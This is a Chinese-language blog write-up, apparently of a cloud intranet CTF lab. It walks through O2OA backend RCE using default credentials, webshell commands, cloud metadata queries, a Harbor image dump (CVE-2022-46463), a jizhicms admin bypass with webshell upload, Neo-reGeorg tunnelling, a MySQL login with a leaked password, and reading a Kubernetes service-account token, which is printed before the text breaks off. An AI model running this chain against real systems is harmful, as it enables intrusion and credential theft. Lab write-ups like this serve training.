@@ -1,0 +1,786 @@
+<!DOCTYPE html>
+<html data-color-mode="dark" data-dark-theme="dark" data-light-theme="light" lang="zh-CN">
+<head>
+    <meta content="text/html; charset=utf-8" http-equiv="content-type" />
+    <meta name="viewport" content="width=device-width,initial-scale=1.0">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <link href='https://faabbi.github.io/css/primer.css' rel='stylesheet' />
+    
+    <link rel="icon" href="https://avatars.githubusercontent.com/u/99706997?v=4">
+    <link rel="stylesheet" href="https://faabbi.github.io/css/mj.css?v=20261027b">
+    <noscript><style>.mj-subtitle{opacity:1 !important;}</style></noscript><script>
+        var theme = "dark";
+        try { theme = localStorage.getItem("meek_theme") || "dark"; } catch (e) {}
+        if (["dark", "light", "auto"].indexOf(theme) === -1) { theme = "dark"; }
+        document.documentElement.setAttribute("data-mj-theme", theme);
+        document.documentElement.setAttribute("data-color-mode", theme === "auto" ? (matchMedia("(prefers-color-scheme: dark)").matches ? "dark" : "light") : theme);
+        try {
+            var savedOpacity = localStorage.getItem("mj_bg_opacity");
+            if (savedOpacity !== null && Number.isFinite(Number(savedOpacity))) {
+                document.documentElement.style.setProperty("--mj-bg-opacity", String(1 - Math.max(0, Math.min(100, Number(savedOpacity))) / 100));
+            }
+        } catch (e) {}
+    </script>
+<meta name="description" content="
+第一次打云内网，打的很丑陋，刚开始网络环境很绕，第一次画拓补图，最绕的部分类似这样吧，主要我的攻击路径也比较逆天，从一个宿主一个容器直接打到另一个宿主的一个pod里
+
+![358b581e5d47ec85f1498aa61b89107c.png](https://cdn.jsdelivr.net/gh/faabbi/faabbi.github.io@6f33bd336a233f88c96b3f900ce09422c621ea1a/images/cloudnet/358b581e5d47ec85f1498aa61b89107c.png)
+# 外网
+
+有两个web端口，后续补了一次全端口扫也仅此而已了，80是个死页面
+
+```bash
+root@VM-8-5-ubuntu:~# fscan -h 39.101.137.37
+
+   ___                              _
+  / _ \     ___  ___ _ __ __ _  ___| | __
+ / /_\/____/ __|/ __| '__/ _` |/ __| |/ /
+/ /_\\_____\__ \ (__| | | (_| | (__|   <
+\____/     |___/\___|_|  \__,_|\___|_|\_\
+                     fscan version: 1.8.4
+start infoscan
+39.101.137.37:80 open
+39.101.137.37:22 open
+39.101.137.37:8080 open
+[*] alive ports len is: 3
+start vulscan
+[*] WebTitle http://39.101.137.37      code:200 len:12592  title:广城市人民医院
+[*] WebTitle http://39.101.137.37:8080 code:200 len:282    title:None
+```
+
+入口是个O2OA，网页源码清一色的9.1.2，大概率就是版本了
+
+![Pasted image 20261209080448.png](https://cdn.jsdelivr.net/gh/faabbi/faabbi.github.io@d3b6d6d8182f88ab2b6c1d12c77f735b1c674563/images/cloudnet/Pasted%20image%2020261209080448.png)
+
+漏洞信息有个前台RCE和后台RCE https://xz.aliyun.com/news/17047   登录凭据默认是xadmin/o2oa@2022，我是通过后台RCE打进去的，默认凭据就能登上，接下来按漏洞利用方式打即可，但是保存人员信息时候会返回超过最大长度无法保存，ai说是`$pwd` 函数内部没有 `return` 字符串；`extension.password` 也以 `exec(a);` 结束，同样没有返回字符串。">
+<meta property="og:title" content="Cloudnet">
+<meta property="og:description" content="
+第一次打云内网，打的很丑陋，刚开始网络环境很绕，第一次画拓补图，最绕的部分类似这样吧，主要我的攻击路径也比较逆天，从一个宿主一个容器直接打到另一个宿主的一个pod里
+
+![358b581e5d47ec85f1498aa61b89107c.png](https://cdn.jsdelivr.net/gh/faabbi/faabbi.github.io@6f33bd336a233f88c96b3f900ce09422c621ea1a/images/cloudnet/358b581e5d47ec85f1498aa61b89107c.png)
+# 外网
+
+有两个web端口，后续补了一次全端口扫也仅此而已了，80是个死页面
+
+```bash
+root@VM-8-5-ubuntu:~# fscan -h 39.101.137.37
+
+   ___                              _
+  / _ \     ___  ___ _ __ __ _  ___| | __
+ / /_\/____/ __|/ __| '__/ _` |/ __| |/ /
+/ /_\\_____\__ \ (__| | | (_| | (__|   <
+\____/     |___/\___|_|  \__,_|\___|_|\_\
+                     fscan version: 1.8.4
+start infoscan
+39.101.137.37:80 open
+39.101.137.37:22 open
+39.101.137.37:8080 open
+[*] alive ports len is: 3
+start vulscan
+[*] WebTitle http://39.101.137.37      code:200 len:12592  title:广城市人民医院
+[*] WebTitle http://39.101.137.37:8080 code:200 len:282    title:None
+```
+
+入口是个O2OA，网页源码清一色的9.1.2，大概率就是版本了
+
+![Pasted image 20261209080448.png](https://cdn.jsdelivr.net/gh/faabbi/faabbi.github.io@d3b6d6d8182f88ab2b6c1d12c77f735b1c674563/images/cloudnet/Pasted%20image%2020261209080448.png)
+
+漏洞信息有个前台RCE和后台RCE https://xz.aliyun.com/news/17047   登录凭据默认是xadmin/o2oa@2022，我是通过后台RCE打进去的，默认凭据就能登上，接下来按漏洞利用方式打即可，但是保存人员信息时候会返回超过最大长度无法保存，ai说是`$pwd` 函数内部没有 `return` 字符串；`extension.password` 也以 `exec(a);` 结束，同样没有返回字符串。">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://faabbi.github.io/post/Cloudnet.html">
+<meta property="og:image" content="https://avatars.githubusercontent.com/u/99706997?v=4">
+<title>Cloudnet</title>
+<link href="https://faabbi.github.io/css/starry-night.css" rel="stylesheet" />
+
+
+</head>
+
+<style>
+.copy-feedback {
+    display: none;
+    position: absolute;
+    top: 10px;
+    right: 50px;
+    color: var(--color-fg-on-emphasis);
+    background-color: var(--color-fg-muted);
+    border-radius: 3px;
+    padding: 5px 8px;
+    font-size: 12px;
+}
+</style>
+
+
+
+
+<body>
+    <a class="mj-skip" href="#content">跳到内容</a>
+    <div id="mjBg" aria-hidden="true"></div>
+    
+    <nav id="mjNav" aria-label="主导航">
+        <a class="mj-nav-item" href="https://faabbi.github.io/">首页</a><a class="mj-nav-item" href="https://faabbi.github.io/tag.html#WP">WP</a><a class="mj-nav-item" href="https://faabbi.github.io/link.html">友链</a><a class="mj-nav-item" href="https://faabbi.github.io/about.html">关于</a><a class="mj-nav-item" href="https://github.com/faabbi" target="_blank" rel="noopener">GitHub</a>
+    </nav>
+    
+    <div id="header">
+<h1 class="postTitle">Cloudnet</h1>
+<div class="title-right">
+    <a href="https://faabbi.github.io" id="buttonHome" class="btn btn-invisible circle" title="首页">
+        <svg class="octicon" width="16" height="16">
+            <path id="pathHome" fill-rule="evenodd"></path>
+        </svg>
+    </a>
+    
+    <a href="https://github.com/faabbi/faabbi.github.io/issues/57" target="_blank" class="btn btn-invisible circle" title="Issue">
+        <svg class="octicon" width="16" height="16">
+            <path id="pathIssue" fill-rule="evenodd"></path>
+        </svg>
+    </a>
+    
+
+    <button type="button" class="btn btn-invisible circle" onclick="modeSwitch();" aria-label="切换主题" title="切换主题">
+        <svg class="octicon" width="16" height="16" >
+            <path id="themeSwitch" fill-rule="evenodd"></path>
+        </svg>
+    </button>
+
+</div>
+</div>
+    <main id="content" tabindex="-1">
+<div class="markdown-body" id="postBody"><p>第一次打云内网，打的很丑陋，刚开始网络环境很绕，第一次画拓补图，最绕的部分类似这样吧，主要我的攻击路径也比较逆天，从一个宿主一个容器直接打到另一个宿主的一个pod里</p>
+<p><a target="_blank" rel="noopener noreferrer nofollow" href="https://camo.githubusercontent.com/bd69231b99d266ea6f21e2a05a80bf5100ee318eed9e3b6c596b0dcca2c3f2a9/68747470733a2f2f63646e2e6a7364656c6976722e6e65742f67682f6661616262692f6661616262692e6769746875622e696f40366633336264333336613233336638386339366233663930306365303934323263363231656131612f696d616765732f636c6f75646e65742f33353862353831653564343765633835663134393861613631623839313037632e706e67"><img src="https://camo.githubusercontent.com/bd69231b99d266ea6f21e2a05a80bf5100ee318eed9e3b6c596b0dcca2c3f2a9/68747470733a2f2f63646e2e6a7364656c6976722e6e65742f67682f6661616262692f6661616262692e6769746875622e696f40366633336264333336613233336638386339366233663930306365303934323263363231656131612f696d616765732f636c6f75646e65742f33353862353831653564343765633835663134393861613631623839313037632e706e67" alt="358b581e5d47ec85f1498aa61b89107c.png" data-canonical-src="https://cdn.jsdelivr.net/gh/faabbi/faabbi.github.io@6f33bd336a233f88c96b3f900ce09422c621ea1a/images/cloudnet/358b581e5d47ec85f1498aa61b89107c.png" style="max-width: 100%;"></a></p>
+<h1>外网</h1>
+<p>有两个web端口，后续补了一次全端口扫也仅此而已了，80是个死页面</p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">root@VM-8-5-ubuntu:<span class="pl-k">~</span><span class="pl-c"><span class="pl-c">#</span> fscan -h 39.101.137.37</span>
+
+   ___                              _
+  / _ <span class="pl-cce">\ </span>    ___  ___ _ __ __ _  ___<span class="pl-k">|</span> <span class="pl-k">|</span> __
+ / /_<span class="pl-cce">\/</span>____/ __<span class="pl-k">|</span>/ __<span class="pl-k">|</span> <span class="pl-s"><span class="pl-pds">'</span>__/ _` |/ __| |/ /</span>
+<span class="pl-s">/ /_\\_____\__ \ (__| | | (_| | (__|   &lt;</span>
+<span class="pl-s">\____/     |___/\___|_|  \__,_|\___|_|\_\</span>
+<span class="pl-s">                     fscan version: 1.8.4</span>
+<span class="pl-s">start infoscan</span>
+<span class="pl-s">39.101.137.37:80 open</span>
+<span class="pl-s">39.101.137.37:22 open</span>
+<span class="pl-s">39.101.137.37:8080 open</span>
+<span class="pl-s">[*] alive ports len is: 3</span>
+<span class="pl-s">start vulscan</span>
+<span class="pl-s">[*] WebTitle http://39.101.137.37      code:200 len:12592  title:广城市人民医院</span>
+<span class="pl-s">[*] WebTitle http://39.101.137.37:8080 code:200 len:282    title:None</span></pre></div>
+<p>入口是个O2OA，网页源码清一色的9.1.2，大概率就是版本了</p>
+<p><a target="_blank" rel="noopener noreferrer nofollow" href="https://camo.githubusercontent.com/54ee67f87540560b2a5e5013bac8b256a5da020e63dd8d972dda88f3cebb8875/68747470733a2f2f63646e2e6a7364656c6976722e6e65742f67682f6661616262692f6661616262692e6769746875622e696f40643362366436643831383266383861623262366331643132633737663733356231633637343536332f696d616765732f636c6f75646e65742f506173746564253230696d61676525323032303236313230393038303434382e706e67"><img src="https://camo.githubusercontent.com/54ee67f87540560b2a5e5013bac8b256a5da020e63dd8d972dda88f3cebb8875/68747470733a2f2f63646e2e6a7364656c6976722e6e65742f67682f6661616262692f6661616262692e6769746875622e696f40643362366436643831383266383861623262366331643132633737663733356231633637343536332f696d616765732f636c6f75646e65742f506173746564253230696d61676525323032303236313230393038303434382e706e67" alt="Pasted image 20261209080448.png" data-canonical-src="https://cdn.jsdelivr.net/gh/faabbi/faabbi.github.io@d3b6d6d8182f88ab2b6c1d12c77f735b1c674563/images/cloudnet/Pasted%20image%2020261209080448.png" style="max-width: 100%;"></a></p>
+<p>漏洞信息有个前台RCE和后台RCE <a href="https://xz.aliyun.com/news/17047" rel="nofollow">https://xz.aliyun.com/news/17047</a>   登录凭据默认是xadmin/o2oa@2022，我是通过后台RCE打进去的，默认凭据就能登上，接下来按漏洞利用方式打即可，但是保存人员信息时候会返回超过最大长度无法保存，ai说是<code class="notranslate">$pwd</code> 函数内部没有 <code class="notranslate">return</code> 字符串；<code class="notranslate">extension.password</code> 也以 <code class="notranslate">exec(a);</code> 结束，同样没有返回字符串。因此整段脚本仍会被当作初始密码加密，继续触发 416 字符错误。这里让ai改一下打就行了，不过80和8080不再一台机器上，当时往html目录写了半天一直以为漏洞失败了，后来写成<code class="notranslate">echo test &gt; servers/webServer/test.txt</code>就行了，直接往8080写</p>
+<p>拿到rce，<strong>O2OA 后台 GraalVM 脚本执行 → 写入预编译 Java Servlet → 重启 Jetty 加载</strong>。直接落地个webshell，靶机出网，直接弹shell拿flag即可</p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">root@VM-8-5-ubuntu:<span class="pl-k">~</span><span class="pl-c"><span class="pl-c">#</span> curl http://39.101.137.37:8080/test.txt</span>
+<span class="pl-c1">test</span>
+root@VM-8-5-ubuntu:<span class="pl-k">~</span><span class="pl-c"><span class="pl-c">#</span> curl -G --data-urlencode "cmd=id" "http://39.101.137.37:8080/shell"</span>
+uid=0(root) gid=0(root) groups=0(root)</pre></div>
+<h1>VPC+内网</h1>
+<p>这里进来看是docker想逃逸，但是逃不出去，后来cdk扫出来了阿里云内网可以访问</p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">[  Discovery - Cloud Provider Metadata API  ]
+2026/12/08 09:20:23 failed to dial Volcano Engine (Volcengine) API.
+        Alibaba Cloud Metadata API available <span class="pl-k">in</span> http://100.100.100.200/latest/meta-data/
+        Docs: https://help.aliyun.com/knowledge_detail/49122.html
+2026/12/08 09:20:24 failed to dial Azure API.
+2026/12/08 09:20:24 failed to dial Google Cloud API.
+2026/12/08 09:20:24 failed to dial Tencent Cloud API.
+2026/12/08 09:20:25 failed to dial OpenStack API.
+2026/12/08 09:20:26 failed to dial Amazon Web Services (AWS) API.
+2026/12/08 09:20:27 failed to dial ucloud API.</pre></div>
+<pre class="notranslate"><code class="notranslate">/latest/meta-data/instance-id 实例 ID
+
+/latest/meta-data/region-id 地域
+
+/latest/meta-data/zone-id 可用区
+
+/latest/meta-data/hostname 主机名
+
+/latest/meta-data/public-ipv4 公网 IP
+
+/latest/meta-data/private-ipv4 内网 IP
+
+/latest/meta-data/ram/security-credentials/ RAM 角色临时凭证
+
+/latest/user-data 创建实例时设置的初始化数据
+</code></pre>
+<p>可以看到云vpc内网ip，但是这是个docker容器实际上，走了一层nat转发，172.22.18.23目前宿主机的ip，docker可达18网段</p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">root@228d6bc6421b:/opt/o2server# curl http://100.100.100.200/latest/meta-data/private-ipv4<span class="pl-k">;</span><span class="pl-c1">echo</span>
+172.22.18.23</pre></div>
+<p>fscan扫一下的信息，这里我的思路是先取harbor看看公开镜像，然后扒拉扒拉信息，然后打进29或者61，如果能打进去61，直接就拿下整个k8s集群了，<strong>但是显然没有这么好打</strong></p>
+<markdown-accessiblity-table><table role="table">
+<thead>
+<tr>
+<th>主机</th>
+<th>开放端口</th>
+<th>服务/Web 信息</th>
+<th>备注</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>172.22.18.29</td>
+<td>22、9000</td>
+<td>22 SSH；9000 为 MinIO，<code class="notranslate">/</code> 307 跳转到 <code class="notranslate">/minio/</code>，<code class="notranslate">/minio/</code> 标题 <code class="notranslate">MinIO Browser</code></td>
+<td>对象存储服务</td>
+</tr>
+<tr>
+<td>172.22.18.61</td>
+<td>22、80、10250</td>
+<td>22 SSH；80 标题 <code class="notranslate">医院内部平台</code>；10250 HTTPS 返回 404</td>
+<td>10250 常见为 kubelet API 端口</td>
+</tr>
+<tr>
+<td>172.22.18.64</td>
+<td>22、80</td>
+<td>22 SSH；80 标题 <code class="notranslate">Harbor</code></td>
+<td>InfoScan 识别为 Harbor；PocScan 发现 <code class="notranslate">/swagger.json</code> 存在 swagger-ui 未授权</td>
+</tr>
+</tbody>
+</table></markdown-accessiblity-table>
+<p>把Harbor镜像拉下来</p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">root@228d6bc6421b:<span class="pl-k">~</span>/CVE-2022-46463# python3 harbor.py http://172.22.18.64 --dump_all
+[<span class="pl-k">*</span>] API version used v2.0
+[+] public/mysql
+[+] Dumping <span class="pl-c1">:</span> public/mysql:5.6
+    [+] Downloading <span class="pl-c1">:</span> 35b2232c987ef3e6249ed229afcca51cd83320e08f6700022f4a3644a11f00f2
+    [+] Downloading <span class="pl-c1">:</span> fc55c00e48f2fdde6d83ae9d26de0ad33b91d6861f3e6f356633922f00ca33e0
+    [+] Downloading <span class="pl-c1">:</span> 0030405130e3a248f40e6465e6667e3926cb8b0a8f7e558772ca6a0c58ea9c0e
+    [+] Downloading <span class="pl-c1">:</span> e1fef7f6a8d192093b8b7c303388112ca9ace69c45690f801dedb435bb4d1327
+    [+] Downloading <span class="pl-c1">:</span> 1c76272398bb61b196a14a8eacdee77dd3337638b3eddf3815107fa6fdb507e6
+    [+] Downloading <span class="pl-c1">:</span> f57e698171b646d432b1ffdf81ea1983278fe79ff560e5a1d12ccf0fe15bdd3d
+    [+] Downloading <span class="pl-c1">:</span> f5b825b269c0c5e254d28469fcd84eeab4d9eff0817bf38562ec1a1529b3f29c
+    [+] Downloading <span class="pl-c1">:</span> dcb0af686073bf5f2a8f12afa8fcb2c73866ec7465d0fe67c08f5146f9aa186c
+    [+] Downloading <span class="pl-c1">:</span> 27bbfeb886d15ce8628fc7b6e1ac047287dde0863e0ae1e01f61e61390742740
+    [+] Downloading <span class="pl-c1">:</span> 6f70cc8681456d52b0c4c2d10571c2919c14afc8218ba68428197aa298fd3c5f
+    [+] Downloading <span class="pl-c1">:</span> 1f6637f4600d1512fddfb02f66b02d932c7ee19ff9be05398a117af5eb1cbfda
+    [+] Downloading <span class="pl-c1">:</span> e25e67204dfad4791656d2832f1747aa5aac1b101baa43f92c7b6b127682d4a1
+    [+] Downloading <span class="pl-c1">:</span> 6c9dce7dc07e4a265346e84dfbf97992dcc303e33bee48cbf247a7546e1531f9
+[+] Dumping <span class="pl-c1">:</span> public/mysql:897086
+    [+] Downloading <span class="pl-c1">:</span> 35b2232c987ef3e6249ed229afcca51cd83320e08f6700022f4a3644a11f00f2
+    [+] Downloading <span class="pl-c1">:</span> fc55c00e48f2fdde6d83ae9d26de0ad33b91d6861f3e6f356633922f00ca33e0
+    [+] Downloading <span class="pl-c1">:</span> 0030405130e3a248f40e6465e6667e3926cb8b0a8f7e558772ca6a0c58ea9c0e
+    [+] Downloading <span class="pl-c1">:</span> e1fef7f6a8d192093b8b7c303388112ca9ace69c45690f801dedb435bb4d1327
+    [+] Downloading <span class="pl-c1">:</span> 1c76272398bb61b196a14a8eacdee77dd3337638b3eddf3815107fa6fdb507e6
+    [+] Downloading <span class="pl-c1">:</span> f57e698171b646d432b1ffdf81ea1983278fe79ff560e5a1d12ccf0fe15bdd3d
+    [+] Downloading <span class="pl-c1">:</span> f5b825b269c0c5e254d28469fcd84eeab4d9eff0817bf38562ec1a1529b3f29c
+    [+] Downloading <span class="pl-c1">:</span> dcb0af686073bf5f2a8f12afa8fcb2c73866ec7465d0fe67c08f5146f9aa186c
+    [+] Downloading <span class="pl-c1">:</span> 27bbfeb886d15ce8628fc7b6e1ac047287dde0863e0ae1e01f61e61390742740
+    [+] Downloading <span class="pl-c1">:</span> 6f70cc8681456d52b0c4c2d10571c2919c14afc8218ba68428197aa298fd3c5f
+    [+] Downloading <span class="pl-c1">:</span> 1f6637f4600d1512fddfb02f66b02d932c7ee19ff9be05398a117af5eb1cbfda</pre></div>
+<p>让ai提取下敏感信息，jizhicms 2.5.0，扒拉到漏洞，这个php弱比较还真能在真实环境见到<br>
+<a href="https://github.com/CaPowo/jizhicmsRCE">https://github.com/CaPowo/jizhicmsRCE</a><br>
+实际上这里不出网也是可以使用的，越权到后台之后把zip传到靶机上，然靶机访问自己即可</p>
+<pre class="notranslate"><code class="notranslate">MYSQL_ROOT_PASSWORD=Mysqlroot@!123
+MYSQL_DATABASE=jizhicms
+
+账号：admin
+密码哈希：d095ac42ecc4e2da658b9820835fcaf5
+电话：13600136000
+邮箱：123456@qq.com
+
+(1,'web_version',...,'2.5.0',...)
+</code></pre>
+<p>直接以为美美拿下k8s，但是后续发现这个就是个pod，扒拉一圈也没出路，后来看web配置文件发现了个mysql机器，可以直接连上去，curl一下就能拿到mysql地址，这是个k8s 集群内部的虚拟服务地址</p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">root@VM-8-5-ubuntu:<span class="pl-k">~</span><span class="pl-c"><span class="pl-c">#</span> pc python3 ez.py http://172.22.18.61</span>
+[proxychains] config file found: /etc/proxychains4.conf
+[proxychains] preloading /usr/lib/x86_64-linux-gnu/libproxychains.so.4
+[proxychains] DLL init: proxychains-ng 4.16
+[proxychains] Strict chain  ...  127.0.0.1:10001  ...  172.22.18.61:80  ...  OK
+[+] admin bypass succeeded on attempt 26
+[+] PHPSESSID: feee8683a12c8bc9a6329ec88f3efe07
+[+] ZIP uploaded: /static/upload/2026/12/09/20457498.zip
+[+] plugin ZIP downloaded from <span class="pl-k">local</span> CMS path
+[+] plugin ZIP extracted
+[+] WebShell ready: http://172.22.18.61/app/admin/exts/hack/test.php
+[+] Verification: RCE_OK
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+[<span class="pl-k">*</span>] Run commands with: curl -G --data-urlencode <span class="pl-s"><span class="pl-pds">"</span>cmd=id<span class="pl-pds">"</span></span> <span class="pl-s"><span class="pl-pds">"</span>http://172.22.18.61/app/admin/exts/hack/test.php<span class="pl-pds">"</span></span>
+
+root@VM-8-5-ubuntu:<span class="pl-k">~</span><span class="pl-c"><span class="pl-c">#</span> pc -q curl -G --data-urlencode "cmd=cat /var/www/html/conf/config.php" "http://172.22.18.61/app/admin/exts/hack/test.php";echo</span>
+RCE_OK
+<span class="pl-k">&lt;</span><span class="pl-k">?</span>php <span class="pl-k">return</span> array (
+  <span class="pl-s"><span class="pl-pds">'</span>db<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span>
+  array (
+    <span class="pl-s"><span class="pl-pds">'</span>host<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> <span class="pl-s"><span class="pl-pds">'</span>mysql<span class="pl-pds">'</span></span>,
+    <span class="pl-s"><span class="pl-pds">'</span>dbname<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> <span class="pl-s"><span class="pl-pds">'</span>jizhicms<span class="pl-pds">'</span></span>,
+    <span class="pl-s"><span class="pl-pds">'</span>username<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> <span class="pl-s"><span class="pl-pds">'</span>root<span class="pl-pds">'</span></span>,
+    <span class="pl-s"><span class="pl-pds">'</span>password<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> <span class="pl-s"><span class="pl-pds">'</span>Mysqlroot@!123<span class="pl-pds">'</span></span>,
+    <span class="pl-s"><span class="pl-pds">'</span>prefix<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> <span class="pl-s"><span class="pl-pds">'</span>jz_<span class="pl-pds">'</span></span>,
+    <span class="pl-s"><span class="pl-pds">'</span>port<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> <span class="pl-s"><span class="pl-pds">'</span>3306<span class="pl-pds">'</span></span>,
+  ),
+  <span class="pl-s"><span class="pl-pds">'</span>redis<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span>
+  array (
+    <span class="pl-s"><span class="pl-pds">'</span>SAVE_HANDLE<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> <span class="pl-s"><span class="pl-pds">'</span>Redis<span class="pl-pds">'</span></span>,
+    <span class="pl-s"><span class="pl-pds">'</span>HOST<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> <span class="pl-s"><span class="pl-pds">'</span>127.0.0.1<span class="pl-pds">'</span></span>,
+    <span class="pl-s"><span class="pl-pds">'</span>PORT<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> 6379,
+    <span class="pl-s"><span class="pl-pds">'</span>AUTH<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> NULL,
+    <span class="pl-s"><span class="pl-pds">'</span>TIMEOUT<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> 0,
+    <span class="pl-s"><span class="pl-pds">'</span>RESERVED<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> NULL,
+    <span class="pl-s"><span class="pl-pds">'</span>RETRY_INTERVAL<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> 100,
+    <span class="pl-s"><span class="pl-pds">'</span>RECONNECT<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> false,
+    <span class="pl-s"><span class="pl-pds">'</span>EXPIRE<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> 1800,
+  ),
+  <span class="pl-s"><span class="pl-pds">'</span>APP_DEBUG<span class="pl-pds">'</span></span> =<span class="pl-k">&gt;</span> true,
+)<span class="pl-k">;</span> <span class="pl-k">?</span><span class="pl-k">&gt;</span></pre></div>
+<p>搭个隧道</p>
+<pre class="notranslate"><code class="notranslate">云服务器本地 SOCKS5 10002
+  → Neo-reGeorg 客户端
+  → 现有代理 10001
+  → O2OA Docker
+  → 172.22.18.61:80
+  → CMS Pod 中的 neoreg.php
+  → 10.68.192.118:3306
+  
+python3 neoreg.py generate -k cloudnet
+把生成的tunnel.php传到pod的web下即可
+proxychains -f /etc/proxychains4.conf python3 neoreg.py -k cloudnet -u http://172.22.18.61/app/admin/exts/hack/tunnel.php -l 127.0.0.1 -p 10002
+</code></pre>
+<div class="highlight highlight-source-shell"><pre class="notranslate">root@VM-8-5-ubuntu:<span class="pl-k">~</span><span class="pl-c"><span class="pl-c">#</span> pc -q mysql -h 10.68.192.118 -uroot -p'Mysqlroot@!123'</span>
+mysql: [Warning] Using a password on the <span class="pl-c1">command</span> line interface can be insecure.
+Welcome to the MySQL monitor.  Commands end with <span class="pl-k">;</span> or <span class="pl-cce">\g</span>.
+Your MySQL connection id is 646
+Server version: 5.6.51 MySQL Community Server (GPL)
+
+Copyright (c) 2000, 2025, Oracle and/or its affiliates.
+
+Oracle is a registered trademark of Oracle Corporation and/or its
+affiliates. Other names may be trademarks of their respective
+owners.
+
+Type <span class="pl-s"><span class="pl-pds">'</span>help;<span class="pl-pds">'</span></span> or <span class="pl-s"><span class="pl-pds">'</span>\h<span class="pl-pds">'</span></span> <span class="pl-k">for</span> help. Type <span class="pl-s"><span class="pl-pds">'</span>\c<span class="pl-pds">'</span></span> to clear the current input statement.
+
+mysql<span class="pl-k">&gt;</span> show databases<span class="pl-k">;</span>
++--------------------+
+<span class="pl-k">|</span> Database           <span class="pl-k">|</span>
++--------------------+
+<span class="pl-k">|</span> information_schema <span class="pl-k">|</span>
+<span class="pl-k">|</span> jizhicms           <span class="pl-k">|</span>
+<span class="pl-k">|</span> mysql              <span class="pl-k">|</span>
+<span class="pl-k">|</span> performance_schema <span class="pl-k">|</span>
++--------------------+
+4 rows <span class="pl-k">in</span> <span class="pl-c1">set</span> (0.23 sec)
+
+mysql<span class="pl-k">&gt;</span></pre></div>
+<p>这里打udf的时候插件目录不可写，没法进到shell</p>
+<p><a target="_blank" rel="noopener noreferrer nofollow" href="https://camo.githubusercontent.com/ee4b523eb5f2940d2e8707abd37fea35fe24afc40518df8d3d70d4b8def00201/68747470733a2f2f63646e2e6a7364656c6976722e6e65742f67682f6661616262692f6661616262692e6769746875622e696f40326136346538343464643162343232363337623865363431356234366434383964303664643162302f696d616765732f636c6f75646e65742f506173746564253230696d61676525323032303236313230393039353333372e706e67"><img src="https://camo.githubusercontent.com/ee4b523eb5f2940d2e8707abd37fea35fe24afc40518df8d3d70d4b8def00201/68747470733a2f2f63646e2e6a7364656c6976722e6e65742f67682f6661616262692f6661616262692e6769746875622e696f40326136346538343464643162343232363337623865363431356234366434383964303664643162302f696d616765732f636c6f75646e65742f506173746564253230696d61676525323032303236313230393039353333372e706e67" alt="Pasted image 20261209095337.png" data-canonical-src="https://cdn.jsdelivr.net/gh/faabbi/faabbi.github.io@2a64e844dd1b422637b8e6415b46d489d06dd1b0/images/cloudnet/Pasted%20image%2020261209095337.png" style="max-width: 100%;"></a></p>
+<p>可以在mysql机读到k8s的高权限JWT，这也是整个mysql机最高价值的信息了</p>
+<markdown-accessiblity-table><table role="table">
+<thead>
+<tr>
+<th>文件</th>
+<th>价值</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>/run/secrets/kubernetes.io/serviceaccount/token</td>
+<td>K8s API 的 JWT，最关键</td>
+</tr>
+</tbody>
+</table></markdown-accessiblity-table>
+<div class="highlight highlight-source-shell"><pre class="notranslate">mysql<span class="pl-k">&gt;</span> SELECT LOAD_FILE(<span class="pl-s"><span class="pl-pds">'</span>/run/secrets/kubernetes.io/serviceaccount/token<span class="pl-pds">'</span></span>)<span class="pl-k">;</span>
+
+0x65794A68624763694F694A53557A49314E694973496D74705A434936496C525361446433654642685958464E546B67354F556830546E4E776357303063305A70616E64344C556C69587A4E48525531726158466A547A516966512E65794A68645751694F6C7369595842704969776961584E306157387459324569585377695A586877496A6F784F4449344D7A45324D7A55324C434A70595851694F6A45334F5459334F44417A4E545973496D6C7A63794936496D68306448427A4F693876613356695A584A755A58526C6379356B5A575A68645778304C6E4E3259794973496D703061534936496A6C6A59574D354E4745324C575A684D4751744E4745334E4331695954686A4C57517A5A4755335957526B4D54426B4E794973496D7431596D5679626D56305A584D75615738694F6E7369626D46745A584E7759574E6C496A6F695A47566D5958567364434973496D35765A4755694F6E7369626D46745A534936496D35765A4755794969776964576C6B496A6F69596A417A596A55775A5467744F54426B4F533030596A646B4C57466D4D3245744D475A694D6A59334D5755794E6A466D496E3073496E42765A43493665794A755957316C496A6F6962586C7A635777744E6D526D4F4463325A445A6B5979316D4E6E466D5A794973496E56705A434936496D4E6D4D7A4D79596A55784C574D324E4459744E4445784E6930345A4752684C54466D4D444A695A5441794D32466D5A534A394C434A7A5A584A3261574E6C59574E6A623356756443493665794A755957316C496A6F6962586C7A635777694C434A31615751694F694A684E544D794E445A6C4E7930795A44466B4C5451784D7A4D744F474D344F5330355A474E684D574935596D49784E4759696653776964324679626D466D64475679496A6F784E7A6B324E7A677A4F54597A66537769626D4A6D496A6F784E7A6B324E7A67774D7A55324C434A7A645749694F694A7A65584E305A57303663325679646D6C6A5A57466A59323931626E51365A47566D595856736444707465584E7862434A392E7862674D6F6B32734463556C5133646155756D69506D76484B327733584974324A4872385274586B417662356F46754465425970616449505A7247577A67456A764B76494544765F526C796231666F514533536A54456A6E4F68477A677255334848476847466B42677666545855757A6C536730576872787773323451784D6C6278495F62445F4B4D4C474A456E61755439336332326F394145574974325257314A4B697543482D6B59674B2D6E575